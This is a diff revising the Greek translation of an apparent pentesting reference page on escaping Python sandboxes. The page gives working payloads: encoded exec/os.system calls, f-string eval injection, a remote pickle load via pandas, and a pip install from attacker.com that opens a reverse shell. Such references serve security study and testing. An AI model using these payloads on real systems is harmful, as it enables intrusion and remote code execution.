@@ -1,17 +1,17 @@
-# Παράκαμψη Python sandboxes
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Παράκαμψη sandbox Python
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Αυτά είναι μερικά κόλπα για να παρακάμψετε τις προστασίες των Python sandboxes και να εκτελέσετε αυθαίρετες εντολές.<sup>[[1]](#references)[[2]](#references)</sup>
+Μερικά κόλπα για να παρακάμψετε τις προστασίες sandbox της Python και να εκτελέσετε αυθαίρετες εντολές.<sup>[[1]](#references)[[2]](#references)</sup>
 
 {{#ref}}
 js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## Βιβλιοθήκες εκτέλεσης εντολών
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>Βιβλιοθήκες εκτέλεσης εντολών
 
-Το πρώτο πράγμα που πρέπει να μάθετε είναι αν μπορείτε να εκτελέσετε κώδικα απευθείας με κάποια ήδη εισαχθείσα βιβλιοθήκη ή αν μπορείτε να εισαγάγετε κάποια από αυτές τις βιβλιοθήκες:
+Το πρώτο πράγμα που πρέπει να μάθετε είναι αν μπορείτε να εκτελέσετε κώδικα απευθείας με κάποια ήδη εισαγμένη βιβλιοθήκη ή αν μπορείτε να εισαγάγετε οποιαδήποτε από αυτές τις βιβλιοθήκες:
 
 ```python
 os.system("ls")
@@ -46,20 +46,20 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-Να θυμάστε ότι οι συναρτήσεις _**open**_ και _**read**_ μπορούν να είναι χρήσιμες για να **διαβάσετε αρχεία** μέσα στο python sandbox και να **γράψετε κώδικα** που θα μπορούσατε να **εκτελέσετε** για να **παρακάμψετε** το sandbox.
+Να θυμάστε ότι οι συναρτήσεις _**open**_ και _**read**_ μπορούν να φανούν χρήσιμες για την **ανάγνωση αρχείων** μέσα στο sandbox της Python και για τη **συγγραφή κώδικα** τον οποίο θα μπορούσατε να **εκτελέσετε** για να **παρακάμψετε** το sandbox.
 
-> [!CAUTION] > Η συνάρτηση **Python2 input()** επιτρέπει την εκτέλεση κώδικα python πριν καταρρεύσει το πρόγραμμα.
+> [!CAUTION] > Η συνάρτηση **input() της Python 2** επιτρέπει την εκτέλεση κώδικα Python πριν καταρρεύσει το πρόγραμμα.
 
-Η Python προσπαθεί να **φορτώσει βιβλιοθήκες από τον τρέχοντα κατάλογο πρώτα** (η ακόλουθη εντολή θα εμφανίσει από πού φορτώνει η python τις μονάδες): `python3 -c 'import sys; print(sys.path)'`
+Η Python προσπαθεί πρώτα να **φορτώσει βιβλιοθήκες από τον τρέχοντα κατάλογο** (η ακόλουθη εντολή θα εμφανίσει από πού φορτώνει η Python τις μονάδες): `python3 -c 'import sys; print(sys.path)'`
 
-![Παράκαμψη Python sandboxes - Βιβλιοθήκες εκτέλεσης εντολών: Η Python προσπαθεί να φορτώσει βιβλιοθήκες από τον τρέχοντα κατάλογο πρώτα (η ακόλουθη εντολή θα εμφανίσει από πού φορτώνει η python τις μονάδες...](<../../../images/image (559).png>)
+![Παράκαμψη sandbox Python - Βιβλιοθήκες εκτέλεσης εντολών: Η Python προσπαθεί πρώτα να φορτώσει βιβλιοθήκες από τον τρέχοντα κατάλογο (η ακόλουθη εντολή θα εμφανίσει από πού φορτώνει η Python τις μονάδες...](<../../../images/image (559).png>)
 
-## Παράκαμψη pickle sandbox με τα προεγκατεστημένα προεπιλεγμένα πακέτα της python
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>Παράκαμψη του sandbox του pickle με τα προεγκατεστημένα πακέτα της Python
 
-### Προεπιλεγμένα πακέτα
+### <span class="translation-source-anchor" id="default-packages"></span>Προεπιλεγμένα πακέτα
 
 Μπορείτε να βρείτε μια **λίστα προεγκατεστημένων** πακέτων εδώ: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-Σημειώστε ότι από ένα pickle μπορείτε να κάνετε το περιβάλλον python να **εισαγάγει αυθαίρετες βιβλιοθήκες** που είναι εγκατεστημένες στο σύστημα.\
+Σημειώστε ότι μέσω ενός pickle μπορείτε να κάνετε το περιβάλλον Python να **εισαγάγει αυθαίρετες βιβλιοθήκες** που είναι εγκατεστημένες στο σύστημα.\
 Για παράδειγμα, το ακόλουθο pickle, όταν φορτωθεί, θα εισαγάγει τη βιβλιοθήκη pip για να τη χρησιμοποιήσει:
 
 ```python
@@ -75,9 +75,9 @@ class P(object):
 print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 ```
 
-Για περισσότερες πληροφορίες σχετικά με το πώς λειτουργεί το pickle, δείτε εδώ: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
+Για περισσότερες πληροφορίες σχετικά με τη λειτουργία του pickle, δείτε εδώ: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
 
-### Πακέτο Pip
+### <span class="translation-source-anchor" id="pip-package"></span>Πακέτο pip
 
 Κόλπο που κοινοποίησε ο **@isHaacK**
 
@@ -88,33 +88,33 @@ pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-Μπορείτε να κατεβάσετε εδώ το πακέτο για τη δημιουργία του reverse shell. Σημειώστε ότι, πριν το χρησιμοποιήσετε, πρέπει να το **αποσυμπιέσετε, να αλλάξετε το `setup.py` και να βάλετε την IP σας για το reverse shell**:
+Μπορείτε να κατεβάσετε το πακέτο για τη δημιουργία του reverse shell εδώ. Σημειώστε ότι, πριν το χρησιμοποιήσετε, πρέπει να **το αποσυμπιέσετε, να αλλάξετε το `setup.py` και να βάλετε τη διεύθυνση IP σας για το reverse shell**:
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> Αυτό το πακέτο ονομάζεται `Reverse`. Ωστόσο, έχει κατασκευαστεί ειδικά έτσι ώστε, όταν βγείτε από το reverse shell, να αποτύχει η υπόλοιπη εγκατάσταση, επομένως **δεν θα αφήσετε εγκατεστημένο κανένα επιπλέον πακέτο Python στον server** όταν αποχωρήσετε.
+> Αυτό το πακέτο ονομάζεται `Reverse`. Ωστόσο, έχει κατασκευαστεί ειδικά έτσι ώστε, όταν βγείτε από το reverse shell, να αποτύχει η υπόλοιπη εγκατάσταση, ώστε **να μην παραμείνει εγκατεστημένο κανένα επιπλέον πακέτο Python στον διακομιστή** όταν αποχωρήσετε.
 
-## Δοκιμή αξιολόγησης εκφράσεων Python
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Έλεγχος αξιολόγησης εκφράσεων Python
 
-Όταν μια είσοδος φαίνεται να αξιολογείται ως έκφραση Python, μια αβλαβής κλήση της `str()` μπορεί να βοηθήσει να επιβεβαιωθεί ότι το αποτέλεσμα εκτελείται και δεν επιστρέφεται αυτούσιο. Προσαρμόστε τα εισαγωγικά που την περιβάλλουν ανάλογα με το πλαίσιο της έγχυσης:<sup>[[19]](#references)</sup>
+Όταν φαίνεται ότι μια είσοδος αξιολογείται ως έκφραση Python, μια ακίνδυνη κλήση της `str()` μπορεί να βοηθήσει να επιβεβαιωθεί ότι το αποτέλεσμα εκτελείται και δεν επιστρέφεται αυτούσιο. Προσαρμόστε τα εισαγωγικά γύρω της ανάλογα με το πλαίσιο της έγχυσης:<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-Μην αντιμετωπίζετε αυτό το probe από μόνο του ως απόδειξη ότι μπορούν να εκτελεστούν αυθαίρετες εντολές ή εντολές λειτουργικού συστήματος· το sink μπορεί να εκθέτει μόνο μια περιορισμένη γλώσσα εκφράσεων.
+Μην θεωρείτε αυτόν τον έλεγχο από μόνο του απόδειξη ότι μπορούν να εκτελεστούν αυθαίρετες εντολές ή εντολές του λειτουργικού συστήματος· το σημείο εισόδου ενδέχεται να εκθέτει μόνο μια περιορισμένη γλώσσα εκφράσεων.
 
-Σχετικά web entry points: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md) και [deserialization](../../../pentesting-web/deserialization/README.md).
+Σχετικά σημεία εισόδου στον ιστό: [έγχυση προτύπων στην πλευρά του διακομιστή](../../../pentesting-web/ssti-server-side-template-injection/README.md) και [αποσειριοποίηση](../../../pentesting-web/deserialization/README.md).
 
-## Εκτέλεση python code με eval
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Αξιολόγηση κώδικα Python
 
 > [!WARNING]
-> Σημειώστε ότι το exec επιτρέπει συμβολοσειρές πολλών γραμμών και ";", αλλά το eval όχι (ελέγξτε τον walrus operator)
+> Σημειώστε ότι η exec δέχεται συμβολοσειρές πολλών γραμμών και «;», ενώ η eval όχι (δείτε τον τελεστή walrus)
 
-Αν απαγορεύονται ορισμένοι χαρακτήρες, μπορείτε να χρησιμοποιήσετε την αναπαράσταση **hex/octal/B64** για να **παρακάμψετε** τον περιορισμό:
+Αν ορισμένοι χαρακτήρες απαγορεύονται, μπορείτε να χρησιμοποιήσετε την αναπαράσταση **hex/octal/B64** για να **παρακάμψετε** τον περιορισμό:
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### Sinks επαναξιολόγησης F-string
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>Σημεία εισόδου επαναξιολόγησης f-string
 
-Ένα διαφορετικό αλλά πολύ συνηθισμένο σφάλμα είναι να **εισαγάγετε δεδομένα ελεγχόμενα από τον επιτιθέμενο σε μια συμβολοσειρά και έπειτα να αξιολογήσετε αυτή τη συμβολοσειρά ως f-string**. Αυτό **δεν είναι Jinja/SSTI**· ο ίδιος ο διερμηνευτής Python εκτελεί οτιδήποτε τοποθετείται μέσα σε `{...}` κατά το δεύτερο βήμα αξιολόγησης:<sup>[[10]](#references)</sup>
+Ένα διαφορετικό, αλλά πολύ συνηθισμένο σφάλμα είναι η **εισαγωγή δεδομένων ελεγχόμενων από τον εισβολέα σε μια συμβολοσειρά και, στη συνέχεια, η αξιολόγηση αυτής της συμβολοσειράς ως f-string**. Αυτό **δεν** είναι Jinja/SSTI· ο ίδιος ο διερμηνευτής Python εκτελεί οτιδήποτε τοποθετηθεί μέσα στο `{...}` κατά το δεύτερο βήμα αξιολόγησης:<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,26 +157,26 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-Έτσι, αν επιτρέπονται άγκιστρα, εισαγωγικά, τελείες, κάτω παύλες και παρενθέσεις, ένα payload όπως το παρακάτω συνήθως επιτρέπει την εκτέλεση εντολών:
+Επομένως, αν επιτρέπονται άγκιστρα, εισαγωγικά, τελείες, κάτω παύλες και παρενθέσεις, ένα payload όπως το παρακάτω συνήθως επιτρέπει την εκτέλεση εντολών:
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-Αν φιλτράρονται τα κενά ή οι μεταχαρακτήρες του shell, κωδικοποιήστε την εντολή σε Base64 και αποκωδικοποιήστε την μέσα στην έκφραση:
+Αν φιλτράρονται τα κενά ή οι μεταχαρακτήρες του κελύφους, τυλίξτε την εντολή σε Base64 και αποκωδικοποιήστε την μέσα στην έκφραση:
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
 ```
 
-Χρήσιμα μοτίβα για αναζήτηση:
+Χρήσιμα μοτίβα για την αναζήτηση:
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- Κώδικας που δημιουργεί ένα template με δεδομένα χρήστη και έπειτα καλεί `eval`, `exec` ή `compile` στο αναδημιουργημένο string
-- XML/JSON handlers που επικυρώνουν χαρακτήρες με regex, αλλά εξακολουθούν να επιτρέπουν τα `{}` και τα εισαγωγικά
+- Κώδικας που δημιουργεί ένα πρότυπο με δεδομένα χρήστη και, στη συνέχεια, καλεί `eval`, `exec` ή `compile` στη συμβολοσειρά που αναδημιουργήθηκε
+- Χειριστές XML/JSON που επικυρώνουν χαρακτήρες με κανονικές εκφράσεις, αλλά εξακολουθούν να επιτρέπουν τα `{}` και τα εισαγωγικά
 
-Αν το sink βρίσκεται πίσω από ένα Flask endpoint που αναλύει raw XML/bytes από το `request.data`, να θυμάστε ότι το `curl -d` χρησιμοποιεί από προεπιλογή `application/x-www-form-urlencoded`, κάτι που μπορεί να αφήσει το `request.data` κενό. Χρησιμοποιήστε έναν **μη-form** τύπο περιεχομένου αντί γι' αυτό:
+Αν το σημείο εισόδου βρίσκεται πίσω από ένα endpoint Flask που αναλύει ακατέργαστο XML/bytes από το `request.data`, θυμηθείτε ότι το `curl -d` χρησιμοποιεί από προεπιλογή το `application/x-www-form-urlencoded`, κάτι που μπορεί να αφήσει το `request.data` κενό. Χρησιμοποιήστε αντί γι’ αυτό έναν τύπο περιεχομένου **που δεν είναι form** :
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Άλλες βιβλιοθήκες που επιτρέπουν την εκτέλεση κώδικα Python μέσω eval
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Άλλες βιβλιοθήκες που επιτρέπουν την αξιολόγηση κώδικα Python
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-Δείτε επίσης ένα πραγματικό escape από sandboxed evaluator σε PDF generators:
+Δείτε επίσης μια διαφυγή από αξιολογητή σε sandbox, σε πραγματικές συνθήκες, σε γεννήτριες PDF:
 
-- Αξιολόγηση εκφράσεων με τριπλές αγκύλες [[[...]]] στο ReportLab/xhtml2pdf → RCE (CVE-2023-33733). Εκμεταλλεύεται το rl_safe_eval για να αποκτήσει πρόσβαση στα function.__globals__ και os.system από αξιολογούμενα attributes (για παράδειγμα, το χρώμα γραμματοσειράς) και επιστρέφει μια έγκυρη τιμή ώστε η απόδοση να συνεχιστεί ομαλά.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- Αξιολόγηση εκφράσεων τριπλών αγκυλών ReportLab/xhtml2pdf [[[...]]] → RCE (CVE-2023-33733). Εκμεταλλεύεται το rl_safe_eval για να αποκτήσει πρόσβαση στο function.__globals__ και στο os.system μέσω αξιολογημένων χαρακτηριστικών (για παράδειγμα, το χρώμα γραμματοσειράς) και επιστρέφει έγκυρη τιμή ώστε η απόδοση να συνεχιστεί ομαλά.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## Operators και σύντομα tricks
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>Τελεστές και σύντομα τεχνάσματα
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## Η αντιστοίχιση δομικών μοτίβων ως έμμεση ανάγνωση χαρακτηριστικού
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>Αντιστοίχιση δομικών μοτίβων ως έμμεση ανάγνωση χαρακτηριστικού
 
-Στην Python 3.10+, ένα μοτίβο κλάσης ελέγχει πρώτα το `isinstance(subject, Class)`. Για ένα μοτίβο θέσεων, η Python αντιστοιχίζει τις θέσεις μέσω του `Class.__match_args__` και διαβάζει εσωτερικά αυτά τα χαρακτηριστικά από το subject.<sup>[[18]](#references)</sup>
+Στην Python 3.10+, ένα μοτίβο κλάσης ελέγχει πρώτα το `isinstance(subject, Class)`. Για ένα θέσης μοτίβο, η Python αντιστοιχίζει τις θέσεις μέσω του `Class.__match_args__` και διαβάζει εσωτερικά αυτά τα χαρακτηριστικά από το subject.<sup>[[18]](#references)</sup>
 
-Ένα φίλτρο AST που απορρίπτει μόνο αναγνώσεις `ast.Attribute` ή κλήσεις `getattr()` μπορεί να μην εντοπίσει αυτήν τη διαδρομή `ast.MatchClass`. Για να λειτουργήσει, πρέπει να επιτρέπεται το `match/case` και να υπάρχει μια αντίστοιχη κλάση της οποίας το `__match_args__` μπορεί να τροποποιηθεί· δεν πρόκειται για bypass όταν το αντικείμενο που ελέγχεται είναι τυλιγμένο σε proxy που επιβάλλει τον ίδιο περιορισμό.<sup>[[17]](#references)</sup>
+Ένα φίλτρο AST που απορρίπτει μόνο αναγνώσεις `ast.Attribute` ή κλήσεις `getattr()` μπορεί να παραβλέψει αυτή τη διαδρομή `ast.MatchClass`. Αυτό απαιτεί να επιτρέπεται το `match/case` και να υπάρχει μια κλάση που να ταιριάζει, της οποίας το `__match_args__` μπορεί να αλλάξει· δεν αποτελεί παράκαμψη όταν το αντικείμενο που ελέγχεται είναι περιτυλιγμένο από proxy που επιβάλλει τον ίδιο περιορισμό.<sup>[[17]](#references)</sup>
 
-Για παράδειγμα, η `namedtuple()` μπορεί να παρέχει μια μεταβλητή κλάση, ακόμη κι όταν τα εκτεθειμένα builtins δεν περιλαμβάνουν το `__build_class__`. Αν φιλτράρονται κυριολεκτικές συμβολοσειρές dunder, δημιουργήστε το όνομα κατά την εκτέλεση. Το παρακάτω μοτίβο ανακτά το `__reduce_ex__` χωρίς να το διαβάζει μέσω σύνταξης χαρακτηριστικών που έχει υποβληθεί· στο sandbox που αναφέρθηκε, το πρωτόκολλο 4 επέστρεψε την πραγματική συνάρτηση Python `copyreg.__newobj__` ως πρώτο στοιχείο της συνταγής ανακατασκευής.<sup>[[17]](#references)</sup>
+Για παράδειγμα, η `namedtuple()` μπορεί να παρέχει μια μεταβλητή κλάση, ακόμη κι όταν τα εκτεθειμένα ενσωματωμένα στοιχεία δεν περιλαμβάνουν το `__build_class__`. Αν φιλτράρονται οι κυριολεκτικές συμβολοσειρές dunder, δημιουργήστε το όνομα κατά τον χρόνο εκτέλεσης. Το παρακάτω μοτίβο ανακτά το `__reduce_ex__` χωρίς να το διαβάζει μέσω σύνταξης χαρακτηριστικού που έχει υποβληθεί· στο αναφερόμενο sandbox, το πρωτόκολλο 4 έδωσε την πραγματική συνάρτηση Python `copyreg.__newobj__` ως πρώτο στοιχείο της συνταγής ανακατασκευής.<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-Ένα δεύτερο μοτίβο κλάσης πρέπει να ταιριάξει με αυτή την πραγματική συνάρτηση, προτού μπορέσει να διαβάσει το `__globals__`. Η αναφερόμενη αντικατάσταση `_safe_type()` επέστρεφε ένα **μεταβλητό proxy τύπου συνάρτησης** για το `type(lambda: None)`, το οποίο παρ’ όλα αυτά περνούσε τον έλεγχο instance συνάρτησης. Μόνο με αυτή την μη ασφαλή συμπεριφορά του proxy μπορεί η παρακάτω συνέχεια να αποκαλύψει το αρχικό λεξικό `__builtins__` και την καταχώριση `__import__` του. Ο πραγματικός, αμετάβλητος τύπος συνάρτησης δεν μπορεί να τροποποιηθεί με αυτόν τον τρόπο. Δείτε την ενότητα [ανάκτηση builtins](#builtins) για τα επόμενα primitives εισαγωγής και εκτέλεσης εντολών.<sup>[[17]](#references)</sup>
+Ένα δεύτερο μοτίβο κλάσης πρέπει να ταιριάξει με αυτήν την πραγματική συνάρτηση προτού μπορέσει να διαβάσει το `__globals__`. Η αναφερόμενη αντικατάσταση `_safe_type()` επέστρεψε ένα **μεταβλητό proxy τύπου συνάρτησης** για το `type(lambda: None)`, το οποίο παρ’ όλα αυτά πέρασε τον έλεγχο στιγμιοτύπου συνάρτησης. Μόνο με αυτήν την επισφαλή συμπεριφορά του proxy μπορεί η ακόλουθη συνέχεια να αποκαλύψει το αρχικό λεξικό `__builtins__` και την καταχώρισή του `__import__`· ο πραγματικός αμετάβλητος τύπος συνάρτησης δεν μπορεί να τροποποιηθεί με αυτόν τον τρόπο. Δείτε την [ανάκτηση των builtins](#builtins) για τα επόμενα πρωτόγονα εισαγωγής και εκτέλεσης εντολών.<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## Παράκαμψη προστασιών μέσω encodings (UTF-7)
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>Παράκαμψη προστασιών μέσω κωδικοποιήσεων (UTF-7)
 
-Στο [**παρόν writeup**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) χρησιμοποιείται το UFT-7 για τη φόρτωση και εκτέλεση αυθαίρετου κώδικα Python μέσα σε ένα φαινομενικό sandbox:<sup>[[11]](#references)</sup>
+Στο [**παρόν writeup**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy), το UFT-7 χρησιμοποιείται για τη φόρτωση και εκτέλεση αυθαίρετου κώδικα Python μέσα σε ένα φαινομενικό sandbox:<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-Είναι επίσης δυνατό να το παρακάμψετε χρησιμοποιώντας άλλες κωδικοποιήσεις, π.χ. `raw_unicode_escape` και `unicode_escape`.
+Είναι επίσης δυνατή η παράκαμψή του με άλλες κωδικοποιήσεις, π.χ. τις `raw_unicode_escape` και `unicode_escape`.
 
-## Εκτέλεση Python χωρίς κλήσεις
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>Εκτέλεση Python χωρίς κλήσεις
 
-Αν βρίσκεστε μέσα σε ένα python jail που **δεν σας επιτρέπει να κάνετε κλήσεις**, υπάρχουν ακόμα τρόποι να **εκτελέσετε αυθαίρετες συναρτήσεις, κώδικα** και **εντολές**.
+Αν βρίσκεστε μέσα σε ένα jail Python που **δεν σας επιτρέπει να κάνετε κλήσεις**, υπάρχουν ακόμη ορισμένοι τρόποι να **εκτελέσετε αυθαίρετες συναρτήσεις και κώδικα** και **εντολές**.
 
-### RCE με [διακοσμητές](https://docs.python.org/3/glossary.html#term-decorator)
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>RCE με [διακοσμητές](https://docs.python.org/3/glossary.html#term-decorator)
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE δημιουργώντας αντικείμενα και κάνοντας overloading
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>RCE μέσω δημιουργίας αντικειμένων και υπερφόρτωσης
 
-Αν μπορείς να **δηλώσεις μια κλάση** και να **δημιουργήσεις ένα αντικείμενο** αυτής της κλάσης, μπορείς να **γράψεις/αντικαταστήσεις διαφορετικές μεθόδους** που μπορούν να **ενεργοποιηθούν** **χωρίς** να χρειάζεται να τις καλέσεις απευθείας.
+Αν μπορείτε να **δηλώσετε μια κλάση** και να **δημιουργήσετε ένα αντικείμενο** αυτής της κλάσης, θα μπορούσατε να **γράψετε/αντικαταστήσετε διάφορες μεθόδους** που μπορούν να **ενεργοποιηθούν** **χωρίς** **να χρειάζεται να τις καλέσετε απευθείας**.
 
-#### RCE με custom classes
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>RCE με προσαρμοσμένες κλάσεις
 
-Μπορείς να τροποποιήσεις ορισμένες **μεθόδους κλάσης** (_αντικαθιστώντας υπάρχουσες μεθόδους κλάσης ή δημιουργώντας μια νέα κλάση_), ώστε να **εκτελούν αυθαίρετο κώδικα** όταν **ενεργοποιούνται**, χωρίς να τις καλείς απευθείας.
+Μπορείτε να τροποποιήσετε ορισμένες **μεθόδους κλάσης** (_αντικαθιστώντας υπάρχουσες μεθόδους κλάσης ή δημιουργώντας μια νέα κλάση_), ώστε να **εκτελούν αυθαίρετο κώδικα** όταν **ενεργοποιούνται** , χωρίς να τις καλέσετε απευθείας.
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### Δημιουργία αντικειμένων με [metaclasses](https://docs.python.org/3/reference/datamodel.html#metaclasses)
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>Δημιουργία αντικειμένων με [μετακλάσεις](https://docs.python.org/3/reference/datamodel.html#metaclasses)
 
-Το βασικό που μας επιτρέπουν οι metaclasses είναι να **δημιουργήσουμε ένα instance μιας κλάσης χωρίς να καλέσουμε απευθείας τον constructor**, δημιουργώντας μια νέα κλάση με την κλάση-στόχο ως metaclass.<sup>[[15]](#references)</sup>
+Το βασικό που μας επιτρέπουν να κάνουμε οι μετακλάσεις είναι να **δημιουργούμε ένα στιγμιότυπο μιας κλάσης χωρίς να καλούμε απευθείας τον κατασκευαστή** , δημιουργώντας μια νέα κλάση με την κλάση-στόχο ως μετακλάση.<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### Δημιουργία αντικειμένων μέσω εξαιρέσεων
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>Δημιουργία αντικειμένων με εξαιρέσεις
 
-Όταν **προκαλείται μια εξαίρεση**, δημιουργείται ένα αντικείμενο της κλάσης **Exception** χωρίς να χρειάζεται να καλέσετε απευθείας τον constructor (ένα τέχνασμα από τον [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
+Όταν **προκαλείται μια εξαίρεση** , **δημιουργείται** ένα αντικείμενο της **Exception** , χωρίς να χρειάζεται να καλέσετε απευθείας τον κατασκευαστή (ένα τέχνασμα από τον/την [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### Περισσότερο RCE
+### <span class="translation-source-anchor" id="more-rce"></span>Περισσότερα RCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### Ανάγνωση αρχείου με builtins help & license
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>Ανάγνωση αρχείων με τα builtins help και license
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,24 +434,24 @@ with (a as b):
     pass
 ```
 
-## Ενσωματωμένα
+## <span class="translation-source-anchor" id="builtins"></span>Ενσωματωμένα στοιχεία
 
-- [**Ενσωματωμένες συναρτήσεις της python2**](https://docs.python.org/2/library/functions.html)
-- [**Ενσωματωμένες συναρτήσεις της python3**](https://docs.python.org/3/library/functions.html)
+- [**Ενσωματωμένες συναρτήσεις της Python 2**](https://docs.python.org/2/library/functions.html)
+- [**Ενσωματωμένες συναρτήσεις της Python 3**](https://docs.python.org/3/library/functions.html)
 
-Αν μπορείτε να αποκτήσετε πρόσβαση στο αντικείμενο **`__builtins__`**, μπορείτε να εισαγάγετε βιβλιοθήκες (σημειώστε ότι εδώ θα μπορούσατε επίσης να χρησιμοποιήσετε άλλη αναπαράσταση συμβολοσειράς που εμφανίζεται στην τελευταία ενότητα):
+Αν έχετε πρόσβαση στο αντικείμενο **`__builtins__`** , μπορείτε να εισαγάγετε βιβλιοθήκες (σημειώστε ότι εδώ θα μπορούσατε επίσης να χρησιμοποιήσετε άλλη αναπαράσταση συμβολοσειράς, όπως αυτή που εμφανίζεται στην τελευταία ενότητα):
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### Χωρίς Builtins
+### <span class="translation-source-anchor" id="no-builtins"></span>Χωρίς Builtins
 
-Όταν δεν έχετε `__builtins__`, δεν θα μπορείτε να κάνετε import τίποτα ούτε καν να διαβάσετε ή να γράψετε αρχεία, καθώς **όλες οι global functions** (όπως οι `open`, `import`, `print`...) **δεν έχουν φορτωθεί**.\
-Ωστόσο, **από προεπιλογή η python εισάγει πολλά modules στη μνήμη**. Αυτά τα modules μπορεί να φαίνονται αβλαβή, αλλά κάποια από αυτά **εισάγουν επίσης επικίνδυνες** λειτουργίες στο εσωτερικό τους, στις οποίες μπορεί να αποκτηθεί πρόσβαση για την επίτευξη ακόμη και **arbitrary code execution**.<sup>[[4]](#references)[[5]](#references)</sup>
+Όταν δεν έχετε `__builtins__`, δεν θα μπορείτε να εισαγάγετε τίποτα ούτε καν να διαβάσετε ή να γράψετε αρχεία, καθώς **όλες οι καθολικές συναρτήσεις** (όπως οι `open`, `import`, `print`...) **δεν έχουν φορτωθεί**.\
